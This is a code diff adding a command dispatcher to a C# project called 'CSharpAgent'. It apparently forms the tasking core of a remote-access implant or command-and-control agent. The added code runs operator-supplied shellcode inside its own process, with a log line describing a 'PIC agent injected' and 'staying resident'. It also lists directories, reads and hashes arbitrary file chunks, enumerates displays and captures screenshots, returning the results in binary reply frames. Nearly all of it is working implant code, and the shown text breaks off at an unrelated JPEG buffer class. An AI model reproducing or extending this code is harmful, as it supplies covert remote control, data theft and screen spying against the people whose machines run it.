@@ -1,7 +1,301 @@
 using System;
+using System.Text;
 
 namespace CSharpAgent
 {
+    public static class Commands
+    {
+        internal static byte[] Dispatch(byte[] command)
+        {
+            var corrId = command.Length >= 5 ? BinaryReader.ReadU32(command, 1) : 0;
+            if (command.Length == 0) return Reply(2, 0);
+            if (command[0] == 10)
+            {
+                Logger.Error("[exit] cmd 0x0A - operator Exit, Environment.Exit(0) kills this process now");
+                Environment.Exit(0);
+                return null; // unreachable - Exit never returns
+            }
+            if (command[0] == 12)
+            {
+                try
+                {
+                    var binLen = command.Length >= 9 ? (int)BinaryReader.ReadU32(command, 5) : 0;
+                    if (binLen <= 0 || binLen > command.Length - 9)
+                    {
+                        Logger.Error("[exit] 0x0C - bad or missing payload length, replying status 1 (nothing to inject)");
+                        return Reply(1, corrId); // no/short payload => nothing to inject
+                    }
+                    var payload = new byte[binLen];
+                    Array.Copy(command, 9, payload, 0, binLen);
+                    var start = 9 + binLen;
+                    while (start < command.Length)
+                    {
+                        var nl = Array.IndexOf(command, (byte)'\n', start);
+                        var end = nl < 0 ? command.Length : nl;
+                        var line = Encoding.ASCII.GetString(command, start, end - start).TrimEnd('\r');
+                        var eq = line.IndexOf('=');
+                        if (eq > 0)
+                            Environment.SetEnvironmentVariable(line.Substring(0, eq), line.Substring(eq + 1),
+                                EnvironmentVariableTarget.Process);
+                        if (nl < 0) break;
+                        start = nl + 1;
+                    }
+
+                    Logger.Info("[0x0C] inject - payload {0} bytes taken from the command, calling ShellcodeRunner.RunPayload", payload.Length);
+                    ShellcodeRunner.RunPayload(payload);
+
+                    Logger.Info("[0x0C] done - PIC agent injected into this process, staying resident, replying status 0");
+                    return Reply(0, corrId);
+                }
+#if DEBUG
+                catch (Exception ex)
+                {
+                    Logger.Error("[exit] 0x0C failed {0}", ex.Message);
+                    return Reply(1, corrId);
+                }
+#else
+                catch (Exception)
+                {
+                    return Reply(1, corrId);
+                }
+#endif
+            }
+            if (command[0] == 5 || command[0] == 6 || command[0] == 7)
+            {
+                try
+                {
+                    byte[] body;
+                    if (command[0] == 5)
+                    {
+                        byte[] listingBody;
+                        return ReplyWithBody(ListDirectory(command, out listingBody), corrId, listingBody);
+                    }
+                    else
+                    {
+                        if (command.Length < 5 + 16 + 2)
+                            return Reply(1, corrId);
+                        var path = DecodePath(command, 5 + 16);
+                        if (path == null)
+                            body = null;
+                        else if (command[0] == 6)
+                            body = GetFileContent(path,
+                                BinaryReader.ReadU64(command, 5 + 8),
+                                BinaryReader.ReadU64(command, 5));
+                        else
+                            body = GetFileChunkHash(path,
+                                BinaryReader.ReadU64(command, 5 + 8),
+                                BinaryReader.ReadU64(command, 5));
+                    }
+                    if (body == null)
+                        Logger.Error("[fs] 0x0{0} filesystem operation failed - replying status 1 (path/open/read/encode failure; see Fs.cs)", command[0]);
+                    return body == null ? Reply(1, corrId) : ReplyWithBody(0, corrId, body);
+                }
+
+                catch (Exception ex)
+                {
+#if DEBUG
+                    Logger.Error("[exit] fs 0x0{0} threw {1}", command[0], ex.Message);
+#endif
+                    return Reply(1, corrId);
+                }
+            }
+            if (command[0] == 8 || command[0] == 9)
+            {
+                try
+                {
+                    byte[] body;
+                    if (command[0] == 8)
+                        body = ScreenCommands.GetDisplays();
+                    else
+                        body = ScreenCommands.GetScreenshot(command);
+                    if (body == null)
+                        Logger.Error("[screen] 0x0{0} screen operation failed - replying status 1 (enumerate/capture/encode failure)", command[0]);
+                    return body == null ? Reply(1, corrId) : ReplyWithBody(0, corrId, body);
+                }
+
+                catch (Exception ex)
+                {
+#if DEBUG
+                    Logger.Error("[exit] screen 0x0{0} threw {1}", command[0], ex.Message);
+#endif
+                    return Reply(1, corrId);
+                }
+            }
+            return Reply(2, corrId);
+        }
+
+        private static byte[] Reply(uint status, uint corrId)
+        {
+            var frame = new byte[8];
+            BinaryWriter.WriteU32(frame, 0, status);
+            BinaryWriter.WriteU32(frame, 4, corrId);
+            return frame;
+        }
+
+        private static byte[] ReplyWithBody(uint status, uint corrId, byte[] body)
+        {
+            var frame = new byte[8 + body.Length];
+            BinaryWriter.WriteU32(frame, 0, status);
+            BinaryWriter.WriteU32(frame, 4, corrId);
+            Buffer.BlockCopy(body, 0, frame, 8, body.Length);
+            return frame;
+        }
+
+        // file system commands
+        private const ulong MaxFileChunkSize = 16UL * 1024 * 1024;
+        private const ulong HashPassCeiling = 0xffff;
+        private const int MaxPathUnits = 2048;
+
+        private static uint ListDirectory(byte[] command, out byte[] body)
+        {
+            ListingRequest request;
+            if (!PagedListing.ParseRequest(command, 5, command.Length - 5, out request))
+                return Refuse(FsErrorCode.MalformedCommand, out body);
+
+            if (request.Block == ListingBlock.Close)
+            {
+                ListingCursors.Default.Close(request.Cursor);
+                body = new byte[0];
+                return 0;
+            }
+
+            string path = DecodePath(command, 5);
+            if (path == null)
+                return Refuse(FsErrorCode.PathTooLong, out body);
+
+            ListingCursors cursors = ListingCursors.Default;
+            ListingCursors.Listing listing;
+            if (request.Block == ListingBlock.Open)
+            {
+                listing = cursors.Open(path, PagedListing.ClampMaxEntries(request.MaxEntries));
+                if (listing == null)
+                    return Refuse(FsErrorCode.CauseOf(cursors.LastOpenStatus, FsErrorCode.OpenFailed), out body);
+            }
+            else
+            {
+                listing = cursors.Find(request.Cursor);
+                if (listing == null)
+                    return Refuse(FsErrorCode.MalformedCommand, out body);
+            }
+
+            ListingPage page;
+            uint errorStatus;
+            byte[] frame = PagedListing.WritePage(listing, new ListingLimits(listing.MaxEntries), out page, out errorStatus);
+            if (frame == null)
+            {
+                cursors.Close(listing.Cursor);
+                return Refuse(FsErrorCode.CauseOf(errorStatus, FsErrorCode.ReadFailed), out body);
+            }
+            if (!page.HasMore)
+                cursors.Close(listing.Cursor);
+
+            if (!page.HasMore && request.Block == ListingBlock.Open)
+                frame = PagedListing.CompactToWholeListing(frame);
+            body = frame;
+            return 0;
+        }
+
+        private static uint Refuse(uint cause, out byte[] body)
+        {
+            Logger.Error("[fs] 0x05 ListDirectory refused - replying status 1 with cause {0}", cause);
+            body = new byte[4];
+            BinaryWriter.WriteU32(body, 0, cause);
+            return 1;
+        }
+
+        // Get file content
+        private static byte[] GetFileContent(string path, ulong offset, ulong count)
+        {
+            if (count > MaxFileChunkSize)
+                count = MaxFileChunkSize;
+
+            var file = File.Open(path, File.ModeRead);
+            if (file == null)
+            {
+                return null;
+            }
+            try
+            {
+                if (!file.SetOffset(offset))
+                    return null;
+
+                var data = new byte[(int)count];
+                ulong bytesRead = 0;
+                if (count > 0)
+                {
+                    int read = file.Read(data);
+                    if (read < 0)
+                    {
+                        return null;
+                    }
+                    bytesRead = (ulong)read;
+                }
+                var body = new byte[8 + (int)bytesRead];
+                BinaryWriter.WriteU64(body, 0, bytesRead);
+                Buffer.BlockCopy(data, 0, body, 8, (int)bytesRead);
+                return body;
+            }
+            finally { file.Close(); }
+        }
+
+        // Get file chunk hash
+        private static byte[] GetFileChunkHash(string path, ulong offset, ulong chunkSize)
+        {
+            if (chunkSize == 0)
+                chunkSize = ulong.MaxValue;
+
+            var file = File.Open(path, File.ModeRead);
+            if (file == null)
+                return null;
+
+            try
+            {
+                var passSize = chunkSize < HashPassCeiling ? chunkSize : HashPassCeiling;
+                var buffer = new byte[(int)passSize];
+                ulong totalRead = 0;
+
+                var sha = new SHA256();
+                while (totalRead < chunkSize)
+                {
+                    var remaining = chunkSize - totalRead;
+                    var toRead = remaining < passSize ? remaining : passSize;
+                    if (!file.SetOffset(offset + totalRead))
+                        return null;
+                    int read = file.Read(buffer);
+                    if (read < 0)
+                        return null;
+                    if (read == 0)
+                        break;
+                    if (read > (int)toRead)
+                        read = (int)toRead;
+                    sha.Update(buffer, 0, read);
+                    totalRead += (ulong)read;
+                }
+
+                var digest = new byte[SHA256Traits.DigestSize];
+                sha.Final(digest, 0);
+                return digest;
+            }
+            finally { file.Close(); }
+        }
+
+        private static string DecodePath(byte[] command, int offset)
+        {
+            char[] path = new char[MaxPathUnits];
+            int length = 0;
+
+            for (var i = offset; i + 1 < command.Length; i += 2)
+            {
+                var c = (char)(command[i] | (command[i + 1] << 8));
+                if (c == '\0') break;
+                path[length++] = c == '/' ? '\\' : c;
+                if (length >= MaxPathUnits) return null;
+            }
+            return new string(path, 0, length);
+        }
+    }
+
+
     internal sealed class JpegBuffer
     {
         private byte[] _data;
